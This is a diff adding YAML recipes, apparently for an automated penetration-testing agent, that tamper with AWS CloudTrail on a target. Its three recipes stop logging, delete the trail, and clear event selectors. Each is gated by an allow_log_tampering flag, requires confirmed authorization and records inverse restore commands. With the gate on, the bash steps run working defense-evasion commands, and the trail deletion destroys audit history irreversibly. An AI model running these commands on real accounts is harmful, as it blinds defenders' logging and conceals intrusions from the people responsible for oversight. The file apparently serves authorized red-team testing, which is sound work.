@@ -1,0 +1,183 @@
+- id: aws-tamper-stop-logging
+  match:
+    asset_type: [ip, service, domain]
+    prior_state: [target-authorization-confirmed, cloud-provider-aws]
+  notes: "CloudTrail stop-logging on authorized {host}, gated by allow_log_tampering (default false). While the gate is off every step prints log_tampering=gated and exits before any AWS call, so the recipe is a verified no-op. With the gate on it discovers the first trail, records the start-logging inverse, stops logging, and verifies the state. No secret is printed."
+  noise: 5
+  entry: admin
+  produces: []
+  reversible: true
+  preconditions: [target-authorization-confirmed, aws-credential]
+  vars: [allow_log_tampering]
+  steps:
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=guard"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-stop-logging missing=aws"; exit 0; }
+          echo "guard=aws-tamper-stop-logging tools=aws"
+      needs_llm: false
+      timeout_seconds: 10
+      continue_on_error: false
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=apply"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-stop-logging missing=aws"; exit 0; }
+          trail=$(timeout 20 env AWS_PAGER= aws cloudtrail describe-trails --query 'trailList[0].Name' --output text 2>/dev/null)
+          if [ -z "$trail" ] || [ "$trail" = "None" ]; then echo "cloudtrail=none"; exit 0; fi
+          printf 'inverse_json={"action":"aws cloudtrail stop-logging --name %s","inverse":"aws cloudtrail start-logging --name %s","target":"%s"}\n' "$trail" "$trail" "$trail"
+          timeout 20 env AWS_PAGER= aws cloudtrail stop-logging --name "$trail" 2>&1 | head -3
+          echo "cloudtrail_stop_logging=applied trail=$trail"
+      needs_llm: false
+      timeout_seconds: 45
+      continue_on_error: true
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=verify"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-stop-logging missing=aws"; exit 0; }
+          trail=$(timeout 20 env AWS_PAGER= aws cloudtrail describe-trails --query 'trailList[0].Name' --output text 2>/dev/null)
+          if [ -z "$trail" ] || [ "$trail" = "None" ]; then echo "cloudtrail=none"; exit 0; fi
+          state=$(timeout 15 env AWS_PAGER= aws cloudtrail get-trail-status --name "$trail" --query 'IsLogging' --output text 2>/dev/null)
+          echo "cloudtrail_logging=$state trail=$trail"
+      needs_llm: false
+      timeout_seconds: 40
+      continue_on_error: true
+    - tool: bash
+      params:
+        handoff: planner
+        objective: 'If CloudTrail logging was stopped on {host}, confirm the gap is authorized and required, capture the evidence, and keep the recorded start-logging inverse for the cleanup pass. Re-enable logging immediately after the objective is met.'
+      needs_llm: true
+      timeout_seconds: 1
+      continue_on_error: false
+
+- id: aws-tamper-delete-trail
+  match:
+    asset_type: [ip, service, domain]
+    prior_state: [target-authorization-confirmed, cloud-provider-aws]
+  notes: "CloudTrail trail deletion on authorized {host}, gated by allow_log_tampering (default false). Off: every step prints log_tampering=gated and makes no AWS call. On: captures the trail bucket and prefix, records a best-effort create-trail inverse, then deletes the trail. This is not fully reversible because historical events are lost, so reversible is false; no secret is printed."
+  noise: 5
+  entry: admin
+  produces: []
+  reversible: false
+  preconditions: [target-authorization-confirmed, aws-credential]
+  vars: [allow_log_tampering]
+  steps:
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=guard"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-delete-trail missing=aws"; exit 0; }
+          echo "guard=aws-tamper-delete-trail tools=aws"
+      needs_llm: false
+      timeout_seconds: 10
+      continue_on_error: false
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=apply"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-delete-trail missing=aws"; exit 0; }
+          trail=$(timeout 20 env AWS_PAGER= aws cloudtrail describe-trails --query 'trailList[0].Name' --output text 2>/dev/null)
+          if [ -z "$trail" ] || [ "$trail" = "None" ]; then echo "cloudtrail=none"; exit 0; fi
+          bucket=$(timeout 20 env AWS_PAGER= aws cloudtrail describe-trails --query 'trailList[0].S3BucketName' --output text 2>/dev/null)
+          prefix=$(timeout 20 env AWS_PAGER= aws cloudtrail describe-trails --query 'trailList[0].S3KeyPrefix' --output text 2>/dev/null)
+          printf 'inverse_json={"action":"aws cloudtrail delete-trail --name %s","inverse":"aws cloudtrail create-trail --name %s --s3-bucket-name %s --s3-key-prefix %s && aws cloudtrail start-logging --name %s","target":"%s"}\n' "$trail" "$trail" "$bucket" "$prefix" "$trail" "$trail"
+          timeout 20 env AWS_PAGER= aws cloudtrail delete-trail --name "$trail" 2>&1 | head -3
+          echo "cloudtrail_delete=applied trail=$trail"
+      needs_llm: false
+      timeout_seconds: 45
+      continue_on_error: true
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=verify"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-delete-trail missing=aws"; exit 0; }
+          remaining=$(timeout 15 env AWS_PAGER= aws cloudtrail describe-trails --query 'length(trailList)' --output text 2>/dev/null)
+          echo "cloudtrail_remaining=$remaining"
+      needs_llm: false
+      timeout_seconds: 30
+      continue_on_error: true
+    - tool: bash
+      params:
+        handoff: planner
+        objective: 'If a CloudTrail trail was deleted on {host}, treat the lost history as irreversible, record it as high-signal activity, and use the captured bucket/prefix for the best-effort create-trail inverse. Do not delete another trail without a new decision.'
+      needs_llm: true
+      timeout_seconds: 1
+      continue_on_error: false
+
+- id: aws-tamper-event-selectors
+  match:
+    asset_type: [ip, service, domain]
+    prior_state: [target-authorization-confirmed, cloud-provider-aws]
+  notes: "CloudTrail event-selector tampering on authorized {host}, gated by allow_log_tampering (default false). Off: every step prints log_tampering=gated and makes no AWS call. On: saves the current selectors to a 0600 file, records the restore inverse, and applies an empty advanced selector list. No secret is printed."
+  noise: 5
+  entry: admin
+  produces: []
+  reversible: true
+  preconditions: [target-authorization-confirmed, aws-credential]
+  vars: [allow_log_tampering]
+  steps:
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=guard"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-event-selectors missing=aws"; exit 0; }
+          echo "guard=aws-tamper-event-selectors tools=aws"
+      needs_llm: false
+      timeout_seconds: 10
+      continue_on_error: false
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=apply"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-event-selectors missing=aws"; exit 0; }
+          trail=$(timeout 20 env AWS_PAGER= aws cloudtrail describe-trails --query 'trailList[0].Name' --output text 2>/dev/null)
+          if [ -z "$trail" ] || [ "$trail" = "None" ]; then echo "cloudtrail=none"; exit 0; fi
+          umask 077
+          saved=/tmp/forge-cloudtrail-selectors-{task_id}.json
+          timeout 15 env AWS_PAGER= aws cloudtrail get-event-selectors --trail-name "$trail" --output json >"$saved" 2>/dev/null
+          if [ ! -s "$saved" ]; then echo "cloudtrail_selectors=unavailable"; exit 0; fi
+          printf 'inverse_json={"action":"aws cloudtrail put-event-selectors --trail-name %s --advanced-event-selectors []","inverse":"aws cloudtrail put-event-selectors --trail-name %s --cli-input-json file://%s","target":"%s"}\n' "$trail" "$trail" "$saved" "$trail"
+          timeout 20 env AWS_PAGER= aws cloudtrail put-event-selectors --trail-name "$trail" --advanced-event-selectors '[]' 2>&1 | head -3
+          echo "cloudtrail_event_selectors=cleared trail=$trail saved=$saved"
+      needs_llm: false
+      timeout_seconds: 50
+      continue_on_error: true
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          gate="{allow_log_tampering}"
+          if [ "$gate" != "true" ]; then echo "log_tampering=gated allow_log_tampering=$gate step=verify"; exit 0; fi
+          command -v aws >/dev/null 2>&1 || { echo "skip=aws-tamper-event-selectors missing=aws"; exit 0; }
+          trail=$(timeout 20 env AWS_PAGER= aws cloudtrail describe-trails --query 'trailList[0].Name' --output text 2>/dev/null)
+          if [ -z "$trail" ] || [ "$trail" = "None" ]; then echo "cloudtrail=none"; exit 0; fi
+          n=$(timeout 15 env AWS_PAGER= aws cloudtrail get-event-selectors --trail-name "$trail" --query 'length(AdvancedEventSelectors)' --output text 2>/dev/null)
+          echo "cloudtrail_advanced_selectors=$n trail=$trail"
+      needs_llm: false
+      timeout_seconds: 40
+      continue_on_error: true
+    - tool: bash
+      params:
+        handoff: planner
+        objective: 'If the CloudTrail event selectors were cleared on {host}, confirm the gap is authorized, capture the evidence, and keep the saved selectors file for the restore inverse. Restore the selectors as soon as the objective is met.'
+      needs_llm: true
+      timeout_seconds: 1
+      continue_on_error: false
